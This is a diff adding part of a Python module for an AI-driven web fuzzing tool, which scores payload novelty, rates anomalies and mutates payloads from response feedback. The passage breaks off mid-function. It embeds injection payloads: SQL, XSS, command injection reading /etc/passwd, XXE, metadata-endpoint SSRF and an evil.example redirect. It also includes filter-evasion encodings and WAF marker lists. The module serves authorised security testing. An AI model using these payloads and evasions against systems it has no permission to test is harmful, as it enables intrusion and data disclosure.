@@ -1,0 +1,1363 @@
+#!/usr/bin/env python3
+"""Adaptive depth layer for ffuf-ai (v5).
+
+Implements the five v4 discovery recommendations as deterministic, testable
+building blocks with no extra runtime dependencies:
+
+1. Novelty scoring against known payload corpora using a hashed char-trigram
+   embedding distance + structural feature coverage, plus an exploration budget.
+2. Anomaly assessment and two-tier reasoning escalation (cheap default, deep
+   pass only for ambiguous / near-miss anomalies).
+3. Response-diff feedback extraction and deterministic feedback-guided
+   mutation (including filter-evasion mutations from observed rejections).
+4. A lightweight stateful session graph (endpoints, identities, resources,
+   response signatures, sequences and data flows).
+5. Verification oracles beyond SSRF: multi-sample timing oracle, DOM/static
+   and optional headless-browser XSS oracle, concurrent state/race oracle and
+   second-order observation oracle.
+
+Everything here is data-driven and conservative: no oracle confirms a finding
+without a positive, correlatable observation.
+"""
+from __future__ import annotations
+
+import hashlib
+import json
+import math
+import os
+import re
+import statistics
+import threading
+import time
+from concurrent.futures import ThreadPoolExecutor
+from html.parser import HTMLParser
+from typing import Any, Callable, Dict, Iterable, List, Optional, Sequence, Tuple
+from urllib.parse import unquote, unquote_plus, urlparse
+
+# ---------------------------------------------------------------------------
+# 1. Novelty scoring + exploration budget
+# ---------------------------------------------------------------------------
+KNOWN_CORPUS_BUILTINS: List[str] = [
+    "' OR '1'='1",
+    "' OR 1=1--",
+    "' OR 1=1#",
+    "admin'--",
+    "') OR ('1'='1",
+    "' UNION SELECT NULL--",
+    '" OR ""=""',
+    "' AND SLEEP(5)--",
+    "1' ORDER BY 1--",
+    "' OR 1=2--",
+    "{{7*7}}",
+    "{{7*'7'}}",
+    "${7*7}",
+    "<%= 7*7 %>",
+    "<script>alert(1)</script>",
+    '"><img src=x onerror=alert(1)>',
+    "<svg/onload=alert(1)>",
+    "javascript:alert(1)",
+    "../../../../etc/passwd",
+    "....//....//etc/passwd",
+    "%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+    "/etc/passwd",
+    "..\\..\\windows\\win.ini",
+    ";id",
+    "|id",
+    "$(id)",
+    "`id`",
+    "&& whoami",
+    "; cat /etc/passwd",
+    "http://169.254.169.254/latest/meta-data/",
+    "http://127.0.0.1:80/",
+    "file:///etc/passwd",
+    '<?xml version="1.0"?><!DOCTYPE x [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>',
+    "%0d%0aSet-Cookie:canary=1",
+    "__proto__[isAdmin]=true",
+    "constructor[prototype][isAdmin]=true",
+    '{"$ne":""}',
+    '{"$gt":""}',
+    "true,$where:'1==1'",
+    "0",
+    "undefined",
+    "null",
+    "42*42",
+    "{}",
+    "!",
+    "index.html",
+    "admin",
+]
+
+FEATURE_PATTERNS: List[Tuple[str, re.Pattern]] = [
+    ("quote", re.compile(r"['\"`]|%27|%22", re.I)),
+    ("angle", re.compile(r"[<>]|%3c|%3e|&lt;|&gt;", re.I)),
+    ("template", re.compile(r"\{\{|\$\{|<%|<%=|#\{|\{%|\$\{", re.I)),
+    ("percent", re.compile(r"%[0-9a-fA-F]{2}")),
+    ("double_encoded", re.compile(r"%25[0-9a-fA-F]{2}|%u[0-9a-fA-F]{4}", re.I)),
+    ("separator", re.compile(r"[;|&]|%3b|%7c|%26|&&|\|\|", re.I)),
+    ("comment", re.compile(r"--|/\*|\*/|%23|#", re.I)),
+    ("shell", re.compile(r"\$\(|`|\||\$IFS|\$\{IFS\}", re.I)),
+    ("traversal", re.compile(r"\.\./|%2e%2e|/etc/passwd|win\.ini|\.\.\\", re.I)),
+    ("crlf", re.compile(r"%0d|%0a|%250d|%250a", re.I)),
+    ("control", re.compile(r"%0[0-9a-f]|%1[0-9a-f]|%7f", re.I)),
+    ("unicode", re.compile(r"\\u[0-9a-fA-F]{4}|&#x?[0-9a-fA-F]+;|[^\x00-\x7f]")),
+    ("sqlish", re.compile(r"\b(?:or|and|union|select|sleep|benchmark|waitfor|where|from|order|substr)\b", re.I)),
+    ("bracket", re.compile(r"[\[\](){}]")),
+    ("backslash", re.compile(r"\\")),
+    ("proto", re.compile(r"__proto__|constructor|prototype", re.I)),
+    ("json_operator", re.compile(r'"(?:\$ne|\$gt|\$where|\$regex)"', re.I)),
+    ("long", re.compile(r".{80,}")),
+]
+
+_NOVELTY_DIMS = 256
+_VEC_CACHE: Dict[str, Dict[int, float]] = {}
+
+
+def _decoded(payload: str) -> str:
+    cur = str(payload or "")
+    for _ in range(2):
+        nxt = unquote_plus(unquote(cur))
+        if nxt == cur:
+            break
+        cur = nxt
+    return cur
+
+
+def _trigram_vector(text: str, dims: int = _NOVELTY_DIMS) -> Dict[int, float]:
+    """Feature-hashed char-trigram TF vector (deterministic, dependency-free)."""
+    key = f"{dims}:{text}"
+    cached = _VEC_CACHE.get(key)
+    if cached is not None:
+        return cached
+    low = _decoded(text).lower()
+    grams: List[str] = []
+    if len(low) < 3:
+        grams = [low] if low else []
+    else:
+        grams = [low[i : i + 3] for i in range(len(low) - 2)]
+    counts: Dict[int, float] = {}
+    for gram in grams:
+        idx = int.from_bytes(hashlib.md5(gram.encode("utf-8", "replace")).digest()[:4], "big") % dims
+        counts[idx] = counts.get(idx, 0.0) + 1.0
+    norm = math.sqrt(sum(v * v for v in counts.values())) or 1.0
+    vec = {k: v / norm for k, v in counts.items()}
+    if len(_VEC_CACHE) < 20000:
+        _VEC_CACHE[key] = vec
+    return vec
+
+
+def structural_terms(payload: str) -> List[str]:
+    text = str(payload or "")
+    return [name for name, rx in FEATURE_PATTERNS if rx.search(text)]
+
+
+def _corpus_lines(seclists_dir: Optional[str] = None, limit: int = 5000) -> Tuple[List[str], List[str]]:
+    """Collect a bounded sample of known payloads from builtins + local corpora."""
+    payloads: List[str] = list(KNOWN_CORPUS_BUILTINS)
+    sources: List[str] = ["builtin_classics"]
+    seen = set(p.lower() for p in payloads)
+    roots: List[Tuple[str, List[str]]] = []
+    try:
+        from ffuf_ai_wordlists import CATEGORY_FILES, find_seclists_dir
+
+        root = find_seclists_dir(seclists_dir)
+        if root:
+            rels: List[str] = []
+            for items in CATEGORY_FILES.values():
+                for rel in items:
+                    if rel not in rels:
+                        rels.append(rel)
+            roots.append((root, rels))
+    except Exception:
+        pass
+    for env_key, rels in (
+        ("PAYLOADS_ALL_THE_THINGS_DIR", ["SQL Injection", "XSS Injection", "File Inclusion", "Command Injection", "Server Side Template Injection", "SSRF"]),
+        ("PATP_DIR", ["SQL Injection", "XSS Injection", "File Inclusion", "Command Injection", "Server Side Template Injection", "SSRF"]),
+    ):
+        env_dir = os.environ.get(env_key)
+        if env_dir and os.path.isdir(env_dir):
+            roots.append((env_dir, rels))
+    added = 0
+    for root, rels in roots:
+        if added >= limit:
+            break
+        sources.append(root)
+        for rel in rels:
+            if added >= limit:
+                break
+            path = os.path.join(root, rel)
+            if not os.path.isfile(path):
+                continue
+            try:
+                with open(path, "r", encoding="utf-8", errors="replace") as fh:
+                    for i, raw in enumerate(fh):
+                        if i > 4000 or added >= limit:
+                            break
+                        line = raw.strip()
+                        if not line or line.startswith("#") or len(line) > 500:
+                            continue
+                        key = line.lower()
+                        if key in seen:
+                            continue
+                        seen.add(key)
+                        payloads.append(line)
+                        added += 1
+            except OSError:
+                continue
+    return payloads, sources
+
+
+class NoveltyScorer:
+    """Deterministic approximate embedding-distance novelty scorer."""
+
+    def __init__(self, corpus: Optional[Iterable[str]] = None, sources: Optional[List[str]] = None):
+        self.sources = list(sources or ["builtin_classics"])
+        corpus_list = [str(x) for x in (corpus if corpus is not None else KNOWN_CORPUS_BUILTINS)]
+        self.corpus_size = len(corpus_list)
+        self.known = {p.strip().lower() for p in corpus_list if p.strip()}
+        self.known_decoded = {_decoded(p).strip().lower() for p in corpus_list if p.strip()}
+        acc: Dict[int, float] = {}
+        vectors = 0
+        for p in corpus_list[:6000]:
+            vec = _trigram_vector(p)
+            if not vec:
+                continue
+            vectors += 1
+            for k, v in vec.items():
+                acc[k] = acc.get(k, 0.0) + v
+        norm = math.sqrt(sum(v * v for v in acc.values())) or 1.0
+        self.centroid = {k: v / norm for k, v in acc.items()}
+        self.vectors_indexed = vectors
+
+    def score(self, payload: str) -> Dict[str, Any]:
+        text = str(payload or "")
+        low = text.strip().lower()
+        dec_low = _decoded(text).strip().lower()
+        vec = _trigram_vector(text)
+        cosine = 0.0
+        if vec and self.centroid:
+            cosine = sum(v * self.centroid.get(k, 0.0) for k, v in vec.items())
+        cosine = max(0.0, min(1.0, cosine))
+        terms = structural_terms(text)
+        # Outside the corpus centroid + lexical novelty combines with structural
+        # syntax diversity so plain words do not look novel just because they are
+        # short/uncommon.
+        distance = max(0.0, min(1.0, 1.0 - cosine))
+        structure = min(1.0, len(terms) / 5.0)
+        score = 0.72 * distance + 0.28 * structure
+        if not terms:
+            # Plain words/identifiers are not "novel payloads" even when their
+            # trigram centroid distance is high.
+            score = min(score, 0.35)
+        in_known = bool(low and (low in self.known or dec_low in self.known_decoded))
+        if in_known:
+            score = min(score, 0.25)
+        score = round(max(0.0, min(1.0, score)), 3)
+        return {
+            "score": score,
+            "cosine": round(cosine, 3),
+            "in_known_corpus": in_known,
+            "structural_terms": terms,
+            "high_novelty": score >= NOVELTY_HIGH_THRESHOLD,
+        }
+
+
+NOVELTY_HIGH_THRESHOLD = 0.55
+
+
+def build_novelty_scorer(
+    seclists_dir: Optional[str] = None,
+    corpus_limit: int = 5000,
+) -> NoveltyScorer:
+    corpus, sources = _corpus_lines(seclists_dir, limit=max(0, int(corpus_limit)))
+    return NoveltyScorer(corpus=corpus, sources=sources)
+
+
+def annotate_payloads(
+    payloads: Iterable[Dict[str, Any]],
+    scorer: Optional[NoveltyScorer],
+) -> List[Dict[str, Any]]:
+    out: List[Dict[str, Any]] = []
+    for p in payloads or []:
+        item = dict(p)
+        if scorer is not None and item.get("payload"):
+            rec = scorer.score(str(item["payload"]))
+            item["novelty_score"] = rec["score"]
+            item["novelty"] = {
+                "score": rec["score"],
+                "in_known_corpus": rec["in_known_corpus"],
+                "structural_terms": rec["structural_terms"][:8],
+                "high_novelty": rec["high_novelty"],
+            }
+        out.append(item)
+    return out
+
+
+def _url_safe_payload(payload: str, url_position: bool) -> str:
+    payload = payload.replace("\r", "").replace("\n", "").strip()
+    if url_position:
+        payload = payload.replace(" ", "%20").replace("#", "%23")
+    return payload
+
+
+def synthetic_novel_payloads(
+    seeds: Optional[Iterable[Dict[str, Any]]] = None,
+    count: int = 8,
+    url_position: bool = True,
+) -> List[Dict[str, Any]]:
+    """Generate high-novelty parser-differential variants from seed payloads.
+
+    These are deliberately non-destructive, single-line mutation combinations
+    (double encoding, comment/keyword splitting, mixed separators) that are
+    unlikely to appear verbatim in static wordlists.
+    """
+    out: List[Dict[str, Any]] = []
+    seen: set = set()
+
+    def add(payload: str, category: str, technique: str, parent: str = "") -> None:
+        p = _url_safe_payload(payload, url_position)
+        if not p or p in seen:
+            return
+        seen.add(p)
+        out.append(
+            {
+                "payload": p,
+                "category": category,
+                "technique": technique,
+                "rationale": "high-novelty exploration variant",
+                "parent_payload": parent,
+                "mutation": "exploration_budget",
+            }
+        )
+
+    base = [
+        ("%2527%2520OR%2520%25271%2527%253D%25271", "sqli", "double-encoded quoted tautology"),
+        ("%27%2F%2A%21OR%2A%2F%201%3D1--", "sqli", "inline-comment keyword split"),
+        ("%27%2509OR%25091%253D1--", "sqli", "double-encoded tab whitespace"),
+        ("%253Csvg%252Fonload%253Dconfirm%25281%2529%253E", "xss", "double-encoded svg handler"),
+        ("%22%20autofocus%20onfocus%3Dalert%281%29%20x%3D%22", "xss", "attribute-breakout autofocus handler"),
+        ("%7B%7B7%2A%277%27%7D%7D", "ssti", "template string-multiplication canary"),
+        ("%24%7B%7B7%2A7%7D%7D", "ssti", "nested template expression canary"),
+        ("%252e%252e%252f%252e%252e%252fetc%252fpasswd", "lfi", "double-encoded traversal"),
+        ("....%2f....%2f....%2fetc%2fpasswd", "lfi", "mixed dot-segment traversal"),
+        ("%3B%24%7BIFS%7Did%3B", "cmdi", "IFS whitespace command separator"),
+        ("%7C%24%7BIFS%7Dwhoami", "cmdi", "IFS pipe command separator"),
+        ("%250d%250aX-Forwarded-Canary%3A%201", "crlf", "double-encoded CRLF header"),
+        ("%7B%22%24regex%22%3A%22.%2A%22%7D", "nosqli", "NoSQL operator regex probe"),
+        ("__proto__.isAdmin%3Dtrue", "prototype_pollution", "prototype dotted setter probe"),
+        ("%2F%2Fevil.example%2F%252F%252Ftarget", "open_redirect", "protocol-relative double slash"),
+    ]
+    for payload, category, technique in base:
+        add(payload, category, technique)
+        if len(out) >= count:
+            return out[:count]
+    for seed in seeds or []:
+        if len(out) >= count:
+            break
+        raw = str(seed.get("payload") or "")
+        if not raw:
+            continue
+        cat = str(seed.get("category") or "novel")
+        if "%" in raw:
+            add(raw.replace("%", "%25"), cat, "double-percent re-encoding variant", raw)
+        else:
+            add(raw + "%20%2F%2Aprobe%2A%2F", cat, "inline comment suffix variant", raw)
+    return out[:count]
+
+
+def ensure_exploration_budget(
+    payloads: List[Dict[str, Any]],
+    scorer: Optional[NoveltyScorer],
+    budget: float = 0.25,
+    url_position: bool = True,
+) -> Tuple[List[Dict[str, Any]], Dict[str, Any]]:
+    """Ensure at least `budget` of payloads are high-novelty without dropping canaries.
+
+    Existing payloads are kept; only the lowest-novelty duplicate-category
+    entries are replaced when the budget is short.
+    """
+    items = [dict(p) for p in payloads or []]
+    if scorer is None or not items:
+        return items, {"budget": budget, "target": 0, "high_novelty": 0, "replaced": 0}
+    items = annotate_payloads(items, scorer)
+    target = max(1, int(math.ceil(len(items) * max(0.0, min(1.0, budget))))) if budget > 0 else 0
+    high = sum(1 for p in items if p.get("novelty", {}).get("high_novelty"))
+    replaced = 0
+    if high < target:
+        existing = {str(p.get("payload")) for p in items}
+        candidates = synthetic_novel_payloads(seeds=items, count=max(target - high + 4, 8), url_position=url_position)
+        candidates = annotate_payloads(candidates, scorer)
+        candidates = [c for c in candidates if c["payload"] not in existing and c.get("novelty", {}).get("high_novelty")]
+        candidates.sort(key=lambda c: c.get("novelty_score", 0.0), reverse=True)
+        for cand in candidates:
+            if high >= target:
+                break
+            # Replace the lowest-novelty payload whose category still has a
+            # representative, so coverage class breadth is preserved.
+            cat_counts: Dict[str, int] = {}
+            for p in items:
+                cat_counts[str(p.get("category"))] = cat_counts.get(str(p.get("category")), 0) + 1
+            ranked = sorted(
+                range(len(items)),
+                key=lambda i: (float(items[i].get("novelty_score", 0.0) or 0.0), i),
+            )
+            swap_idx = None
+            for i in ranked:
+                if items[i].get("novelty", {}).get("high_novelty"):
+                    continue
+                cat = str(items[i].get("category"))
+                if cat_counts.get(cat, 0) > 1 or len(items) <= 1:
+                    swap_idx = i
+                    break
+            if swap_idx is None:
+                break
+            old = items[swap_idx]
+            cand = dict(cand)
+            if not cand.get("parent_payload"):
+                cand["parent_payload"] = old.get("payload", "")
+            # Keep the original category for coverage accounting when it is a
+            # real vulnerability class; retain mutation metadata.
+            if old.get("category") and old.get("category") not in ("generic", "seclists", "wordlist-custom"):
+                cand["category"] = old["category"]
+                cand["technique"] = f"high-novelty exploration variant ({old.get('technique') or 'parser differential'})"
+            else:
+                cand["parent_payload"] = old.get("payload", "")
+            items[swap_idx] = cand
+            existing.add(cand["payload"])
+            high += 1
+            replaced += 1
+    return items, {
+        "budget": round(float(budget), 3),
+        "target": target,
+        "high_novelty": high,
+        "replaced": replaced,
+        "ratio": round(high / max(1, len(items)), 3),
+    }
+
+
+def novelty_summary(
+    payloads: Iterable[Dict[str, Any]],
+    scorer: Optional[NoveltyScorer],
+    budget: float = 0.25,
+    extra: Optional[Dict[str, Any]] = None,
+) -> Dict[str, Any]:
+    scored = []
+    for p in payloads or []:
+        if scorer is not None and p.get("payload"):
+            rec = scorer.score(str(p["payload"]))
+            scored.append((rec["score"], rec["high_novelty"], rec["in_known_corpus"]))
+        elif "novelty_score" in p:
+            s = float(p.get("novelty_score") or 0.0)
+            scored.append((s, s >= NOVELTY_HIGH_THRESHOLD, bool((p.get("novelty") or {}).get("in_known_corpus"))))
+    if not scored:
+        return {"corpus_size": scorer.corpus_size if scorer else 0, "sources": scorer.sources if scorer else [], "budget": budget}
+    vals = [s for s, _, _ in scored]
+    high = sum(1 for _, h, _ in scored if h)
+    known = sum(1 for _, _, k in scored if k)
+    out = {
+        "corpus_size": scorer.corpus_size if scorer else 0,
+        "sources": scorer.sources if scorer else [],
+        "payloads_scored": len(scored),
+        "mean_score": round(sum(vals) / len(vals), 3),
+        "median_score": round(statistics.median(vals), 3),
+        "max_score": round(max(vals), 3),
+        "min_score": round(min(vals), 3),
+        "high_novelty": high,
+        "high_novelty_ratio": round(high / len(scored), 3),
+        "in_known_corpus": known,
+        "exploration_budget": round(float(budget), 3),
+        "budget_met": (high / len(scored)) >= budget if budget > 0 else True,
+        "measure": "hashed_char_trigram_cosine_distance + structural_syntax_coverage",
+    }
+    if extra:
+        out.update(extra)
+    return out
+
+
+# ---------------------------------------------------------------------------
+# 2. Anomaly assessment + escalation policy
+# ---------------------------------------------------------------------------
+HIGH_PRECISION_SIGNALS = {
+    "directory_listing_detected",
+    "private_key_material",
+    "sensitive_credential_material",
+    "possible_lfi_file_content",
+    "possible_command_injection_uid",
+    "possible_unescaped_xss_reflection",
+    "possible_open_redirect_location",
+    "possible_crlf_header_injection",
+    "possible_ssrf_metadata_response",
+}
+
+
+def _signal_family(sig: str) -> str:
+    if sig.startswith("sql_error_signature"):
+        return "sqli"
+    if sig.startswith("possible_template_math_eval"):
+        return "ssti"
+    if sig.startswith("possible_unescaped_xss") or "xss" in sig:
+        return "xss"
+    if "lfi" in sig:
+        return "lfi"
+    if "command" in sig or "uid" in sig:
+        return "cmdi"
+    if "redirect" in sig:
+        return "redirect"
+    if "crlf" in sig:
+        return "crlf"
+    if "ssrf" in sig:
+        return "ssrf"
+    return sig
+
+
+def _hit_explained(hit: Dict[str, Any], findings: Sequence[Dict[str, Any]]) -> bool:
+    """Whether existing confirmed findings already explain this anomaly family."""
+    if not findings:
+        return False
+    sig_fams = {_signal_family(s) for s in (hit.get("signals") or [])}
+    cats = {str(f.get("category") or "").lower().replace(" ", "_") for f in findings}
+    if "sql_injection" in cats:
+        cats.add("sqli")
+    if any(x in cats for x in ("info_disclosure", "infodisclosure")):
+        cats.add("information_disclosure")
+    for fam in sig_fams:
+        if fam in cats:
+            return True
+        if fam == "sqli" and ({"sqli", "sql_injection", "information_disclosure"} & cats):
+            return True
+        if fam == "info" and "information_disclosure" in cats:
+            return True
+    # A clean-signal hit with no new signal but status/shape matching a known
+    # finding family is still not automatically explained unless its payload
+    # category is already covered.
+    return False
+
+
+def assess_anomalies(
+    enriched: Iterable[Dict[str, Any]],
+    baseline: Dict[str, Any],
+    findings: Optional[Sequence[Dict[str, Any]]] = None,
+    leads_count: int = 0,
+    observations_count: int = 0,
+) -> Dict[str, Any]:
+    items = list(enriched or [])
+    findings = list(findings or [])
+    score = 0.0
+    reasons: List[str] = []
+    explained = 0
+    unexplained = 0
+    high_signal_count = 0
+    filter_count = 0
+    timing_count = 0
+    anomalies = 0
+    focused_unexplained = 0
+    base_len = abs(float(baseline.get("length") or 0.0))
+    for h in items:
+        if h.get("baseline_like") and not h.get("signals"):
+            continue
+        anomalies += 1
+        sigs = list(h.get("signals") or [])
+        local = 0.0
+        focused = False
+        if sigs:
+            for s in sigs:
+                local += 4.0 if (s in HIGH_PRECISION_SIGNALS or s.startswith("sql_error_signature") or s.startswith("possible_template_math_eval")) else 2.0
+                high_signal_count += 1
+            focused = True
+            if "signals" not in reasons:
+                reasons.append("signals")
+        status = int(h.get("status") or 0)
+        bstatus = int(h.get("baseline_status") or baseline.get("status") or 0)
+        if status != bstatus:
+            local += 2.0 if status >= 500 or status in (401, 403) else 1.0
+            if 400 <= status < 500:
+                focused = True
+            if "status_change" not in reasons:
+                reasons.append("status_change")
+        if status in (400, 403, 406, 418, 429, 451) or any(
+            k in str(h.get("body_snippet") or "").lower()
+            for k in ("waf", "web application firewall", "request blocked", "forbidden", "not allowed", "mod_security", "cloudflare")
+        ) and status != bstatus:
+            local += 1.5
+            filter_count += 1
+            focused = True
+            if "filter_behavior" not in reasons:
+                reasons.append("filter_behavior")
+        if h.get("reflected"):
+            local += 1.0
+            # Plain reflection (e.g. a search term echoed in JSON) is not by
+            # itself a focused lead; active XSS context is a signal above.
+            if "reflection" not in reasons:
+                reasons.append("reflection")
+        delta = abs(float(h.get("delta_length") or 0.0))
+        if delta > 0:
+            local += min(2.0, 0.6 * math.log10(1.0 + delta))
+            if base_len <= 0 or delta <= max(2000.0, 4.0 * base_len):
+                focused = True
+            if "length_delta" not in reasons:
+                reasons.append("length_delta")
+        if h.get("shape_signature") and h.get("shape_changed"):
+            local += 1.5
+            if "shape_change" not in reasons:
+                reasons.append("shape_change")
+        if isinstance(h.get("duration_ms"), (int, float)) and isinstance(baseline.get("duration_ms"), (int, float)):
+            td = float(h["duration_ms"]) - float(baseline.get("duration_ms"))
+            if td > 750.0:
+                local += 2.5
+                timing_count += 1
+                focused = True
+                if "timing_delta" not in reasons:
+                    reasons.append("timing_delta")
+        score += min(local, 8.0)
+        if _hit_explained(h, findings):
+            explained += 1
+        else:
+            unexplained += 1
+            if focused:
+                focused_unexplained += 1
+    if leads_count:
+        score += min(2.0, 0.5 * leads_count)
+        reasons.append("existing_leads")
+    if observations_count:
+        score += min(1.0, 0.25 * observations_count)
+    level = "none" if anomalies == 0 else ("high" if score >= 10 else ("medium" if score >= 4 else "low"))
+    return {
+        "anomalies": anomalies,
+        "score": round(score, 2),
+        "level": level,
+        "reasons": reasons,
+        "high_signal_count": high_signal_count,
+        "filter_behavior_count": filter_count,
+        "timing_anomaly_count": timing_count,
+        "explained_by_findings": explained,
+        "unexplained_anomalies": unexplained,
+        "focused_unexplained": focused_unexplained,
+        "all_explained": anomalies > 0 and unexplained == 0,
+        # Deep escalation is for focused ambiguous leads (filter/reflection/
+        # timing/partial error), not diffuse high-volume soft diffs.
+        "promising": bool(anomalies > 0 and focused_unexplained > 0 and score >= 2.0),
+    }
+
+
+def decide_escalation(
+    assessment: Dict[str, Any],
+    new_confirmations: int = 0,
+    mode: str = "auto",
+) -> Dict[str, Any]:
+    """Two-tier reasoning policy.
+
+    Cheap is the default for every call. `deep_verify` is only requested for
+    ambiguous/unexplained anomalies that produced no new confirmation in the
+    cheap pass, or when the user explicitly requests deep reasoning.
+    """
+    mode = (mode or "auto").lower()
+    if mode == "deep":
+        return {"tier": "deep", "deep_verify": False, "reason": "forced_deep_mode"}
+    if mode == "cheap":
+        return {"tier": "cheap", "deep_verify": False, "reason": "forced_cheap_mode"}
+    promising = bool(assessment.get("promising"))
+    if promising and int(new_confirmations) == 0:
+        return {
+            "tier": "deep",
+            "deep_verify": True,
+            "reason": "ambiguous_anomaly_without_confirmation",
+        }
+    if assessment.get("all_explained") and int(new_confirmations) > 0:
+        return {"tier": "cheap", "deep_verify": False, "reason": "cheap_pass_confirmed_anomaly"}
+    return {"tier": "cheap", "deep_verify": False, "reason": "cheap_default"}
+
+
+# ---------------------------------------------------------------------------
+# 3. Feedback extraction + feedback-guided mutation
+# ---------------------------------------------------------------------------
+FILTER_BODY_MARKERS = (
+    "web application firewall",
+    "request blocked",
+    "blocked by",
+    "access denied",
+    "forbidden",
+    "not acceptable",
+    "mod_security",
+    "cloudflare",
+    "incapsula",
+    "akamai",
+    "invalid input",
+    "malicious",
+)
+ERROR_BODY_MARKERS = (
+    "sqlite_error",
+    "sql syntax",
+    "syntax error",
+    "stack trace",
+    "exception",
+    "traceback",
+    "internal server error",
+    "odbc",
+    "sqlstate",
+    "ora-",
+)
+TIME_BASED_RE = re.compile(
+    r"(sleep\s*\(|benchmark\s*\(|pg_sleep\s*\(|waitfor\s+delay|dbms_lock\.sleep|heavy\s*query)",
+    re.I,
+)
+
+
+def _reflection_context(body: str, payload: str) -> Optional[Dict[str, Any]]:
+    if not body or not payload:
+        return None
+    variants = [payload, _decoded(payload)]
+    for variant in variants:
+        if not variant or len(variant) < 3:
+            continue
+        idx = body.find(variant)
+        if idx < 0:
+            idx = body.lower().find(variant.lower())
+        if idx >= 0:
+            before = body[max(0, idx - 40) : idx]
+            after = body[idx + len(variant) : idx + len(variant) + 40]
+            context_guess = "html_text"
+            low_before = before.lower()
+            if "<script" in low_before and "</script" not in low_before:
+                context_guess = "script"
+            elif re.search(r"=[\"']?$", before):
+                quote_char = '"' if before.rstrip().endswith('"') else ("'" if before.rstrip().endswith("'") else "")
+                context_guess = "attribute_double" if quote_char == '"' else ("attribute_single" if quote_char == "'" else "attribute")
+            elif before.rstrip().endswith("<"):
+                context_guess = "tag_name"
+            return {
+                "context": context_guess,
+                "before": before[-40:],
+                "after": after[:40],
+            }
+    return None
+
+
+def extract_feedback(
+    hits: Iterable[Dict[str, Any]],
+    baseline: Optional[Dict[str, Any]] = None,
+    limit: int = 8,
+) -> List[Dict[str, Any]]:
+    """Turn enriched hit diffs into compact structured feedback for mutation."""
+    baseline = baseline or {}
+    out: List[Dict[str, Any]] = []
+    ordered = sorted(
+        list(hits or []),
+        key=lambda h: (bool(h.get("signals")), float(h.get("score") or 0.0)),
+        reverse=True,
+    )
+    for h in ordered:
+        if len(out) >= limit:
+            break
+        if h.get("baseline_like") and not h.get("signals") and not h.get("reflected"):
+            continue
+        payload = str(h.get("payload") or "")
+        body = str(h.get("body_snippet") or "")
+        low_body = body.lower()
+        sigs = list(h.get("signals") or [])
+        status = int(h.get("status") or 0)
+        bstatus = int(h.get("baseline_status") or baseline.get("status") or 0)
+        reflected = bool(h.get("reflected"))
+        refl_ctx = _reflection_context(body, payload) if reflected else None
+        filter_behavior = "none"
+        filter_evidence = ""
+        if status in (400, 403, 406, 418, 429, 451) or (
+            status != bstatus and any(m in low_body for m in FILTER_BODY_MARKERS)
+        ):
+            filter_behavior = "rejected"
+            filter_evidence = f"HTTP {status}" + (f" '{next((m for m in FILTER_BODY_MARKERS if m in low_body), '')}'" if any(m in low_body for m in FILTER_BODY_MARKERS) else "")
+        elif reflected:
+            # Was part of the payload transformed/encoded rather than reflected raw?
+            dec = _decoded(payload)
+            encoded_markers = (
+                ("<", "&lt;") in (dec, body)
+                or ("<", "\\u003c") in (dec, body)
+                or ("'", "&#x27;") in (dec, body)
+                or ("'", "&#39;") in (dec, body)
+                or ('"', "&quot;") in (dec, body)
+                or ("'", "&#039;") in (dec, body)
+            )
+            if reflected:
+                filter_behavior = "encoded" if encoded_markers else "reflected"
+                filter_evidence = "payload context transformed or encoded" if encoded_markers else "raw reflection context observed"
+        elif body and ("&lt;" in low_body or "&#x27;" in low_body or "\\u003c" in low_body):
+            if any(tok in _decoded(payload) for tok in ("<", "'", '"')):
+                filter_behavior = "encoded"
+                filter_evidence = "response contains HTML/unicode-encoded payload syntax"
+        elif sigs and any(s.startswith("sql_error_signature") for s in sigs):
+            filter_behavior = "error_echo"
+            filter_evidence = next((s for s in sigs if s.startswith("sql_error_signature")), "")
+        elif any(m in low_body for m in ERROR_BODY_MARKERS):
+            filter_behavior = "error_echo"
+            filter_evidence = "error/exception text in response"
+        elif not h.get("baseline_like") and status == bstatus:
+            filter_behavior = "diff"
+            filter_evidence = f"length delta {h.get('delta_length')}"
+
+        entry = {
+            "payload": payload[:200],
+            "category": str(h.get("category") or "generic")[:60],
+            "technique": str(h.get("technique") or "")[:100],
+            "status": status,
+            "baseline_status": bstatus,
+            "length": h.get("length"),
+            "delta_length": h.get("delta_length"),
+            "content_type": str(h.get("content_type") or "")[:50],
+            "signals": sigs[:6],
+            "reflected": reflected,
+            "reflection_context": refl_ctx,
+            "filter_behavior": filter_behavior,
+            "filter_evidence": filter_evidence[:160],
+            "shape_changed": bool(h.get("shape_changed")),
+            "body_snippet": body[:180],
+            "time_based_candidate": bool(TIME_BASED_RE.search(_decoded(payload))),
+        }
+        out.append(entry)
+    return out
+
+
+def feedback_for_brain(feedback: List[Dict[str, Any]], limit: int = 5) -> List[Dict[str, Any]]:
+    """Compact bounded feedback for prompts (drops snippets)."""
+    compact = []
+    for f in feedback[:limit]:
+        compact.append(
+            {
+                "payload": f.get("payload", "")[:120],
+                "behavior": f.get("filter_behavior"),
+                "evidence": f.get("filter_evidence", "")[:100],
+                "status": f.get("status"),
+                "delta": f.get("delta_length"),
+                "signals": (f.get("signals") or [])[:3],
+                "reflection": (f.get("reflection_context") or {}).get("context") if f.get("reflection_context") else None,
+            }
+        )
+    return compact
+
+
+def generate_feedback_mutations(
+    feedback: List[Dict[str, Any]],
+    count: int = 8,
+    avoid: Optional[Iterable[str]] = None,
+    url_position: bool = True,
+) -> List[Dict[str, Any]]:
+    """Deterministically mutate seed payloads against observed response signals."""
+    if count <= 0:
+        return []
+    seen = set(str(x) for x in (avoid or []))
+    out: List[Dict[str, Any]] = []
+
+    def add(payload: str, category: str, technique: str, reason: str, parent: str = "") -> None:
+        if len(out) >= count:
+            return
+        p = _url_safe_payload(payload, url_position)
+        if not p or p in seen:
+            return
+        seen.add(p)
+        out.append(
+            {
+                "payload": p,
+                "category": category or "generic",
+                "technique": technique[:160],
+                "rationale": f"feedback-guided mutation from {parent[:100]}: {reason}"[:300],
+                "parent_payload": parent[:500],
+                "mutation_reason": reason[:160],
+                "mutation": "feedback_guided",
+            }
+        )
+
+    for fb in feedback or []:
+        if len(out) >= count:
+            break
+        parent = str(fb.get("payload") or "")
+        cat = str(fb.get("category") or "generic")
+        behavior = str(fb.get("filter_behavior") or "none")
+        sig_blob = " ".join(fb.get("signals") or [])
+        ctx = fb.get("reflection_context") or {}
+        low_parent = _decoded(parent).lower()
+        # SQL / error-echo feedback -> confirmations around the same quote context.
